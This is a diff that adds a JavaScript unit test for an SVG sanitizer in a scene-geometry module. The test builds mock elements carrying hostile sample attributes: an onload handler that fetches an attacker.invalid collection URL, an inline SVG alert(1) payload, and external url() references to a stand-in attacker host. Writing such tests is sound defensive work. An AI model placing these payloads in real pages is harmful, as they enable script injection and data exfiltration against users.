@@ -6,6 +6,7 @@ import {
   measureRendererContentBounds, measureRasterAlphaBounds, measureTypography,
   createGeometryProviderRegistry, createDefaultGeometryProviderRegistry,
 } from "../js/scene/geometry/index.js";
+import { sanitizeSvgMeasurementClone } from "../js/scene/geometry/measure-svg-dom.js";
 import { registrationFrame } from "../js/scene/presets/definitions/registration-frame.js";
 import { titlePlate } from "../js/scene/presets/definitions/title-plate.js";
 
@@ -170,4 +171,74 @@ test("default registry identifies raster, SVG and native vector families", () =>
   assert.equal(registry.resolve({ kind: "vector", mimeType: "image/svg+xml" }).providerId, "svg-vector");
   assert.equal(registry.resolve({ elements: [] }).providerId, "native-vector-elements");
   assert.equal(registry.resolve({ kind: "other" }), null);
+});
+
+function mockElement(localName, attributes = {}, children = []) {
+  const element = {
+    localName,
+    attributes: Object.entries(attributes).map(([name, value]) => ({ name, value })),
+    children,
+    parent: null,
+    removeAttribute(name) {
+      this.attributes = this.attributes.filter((attribute) => attribute.name !== name);
+    },
+    hasAttribute(name) {
+      return this.attributes.some((attribute) => attribute.name === name);
+    },
+    getAttribute(name) {
+      return this.attributes.find((attribute) => attribute.name === name)?.value ?? null;
+    },
+    remove() {
+      if (this.parent) this.parent.children = this.parent.children.filter((child) => child !== this);
+    },
+    querySelectorAll(selector) {
+      const nodes = [];
+      const visit = (node) => {
+        for (const child of node.children) {
+          nodes.push(child);
+          visit(child);
+        }
+      };
+      visit(this);
+      if (selector === "*") return nodes;
+      const names = selector.split(",").map((name) => name.trim());
+      return nodes.filter((node) => names.includes(node.localName));
+    },
+  };
+  for (const child of children) child.parent = element;
+  return element;
+}
+
+test("sanitizes SVG measurement clones against active content and external CSS resources", () => {
+  const stylesheet = mockElement("style");
+  const rect = mockElement("rect", {
+    fill: "url(https://attacker.invalid/fill.svg#paint)",
+    stroke: "url( '#local-stroke' )",
+    style: "fill:url(#local-fill);filter:url(https://attacker.invalid/filter.svg#blur)",
+    onload: "fetch('https://attacker.invalid/collect')",
+    href: "data:image/svg+xml,<svg onload='alert(1)'/>",
+  });
+  const image = mockElement("image", {
+    href: "data:image/png;base64,AAAA",
+    "xlink:href": "https://attacker.invalid/image.png",
+  });
+  const root = mockElement("svg", {}, [stylesheet, rect, image]);
+
+  const removed = sanitizeSvgMeasurementClone(root);
+  assert.deepEqual(removed.sort(), [
+    "event-handler",
+    "external-reference",
+    "external-reference",
+    "external-style-resource",
+    "external-style-resource",
+    "stylesheet",
+  ].sort());
+  assert.equal(root.querySelectorAll("*").some((element) => element.localName === "style"), false);
+  assert.equal(rect.hasAttribute("fill"), false);
+  assert.equal(rect.hasAttribute("style"), false);
+  assert.equal(rect.hasAttribute("onload"), false);
+  assert.equal(rect.hasAttribute("href"), false);
+  assert.equal(rect.getAttribute("stroke"), "url( '#local-stroke' )");
+  assert.equal(image.getAttribute("href"), "data:image/png;base64,AAAA");
+  assert.equal(image.hasAttribute("xlink:href"), false);
 });
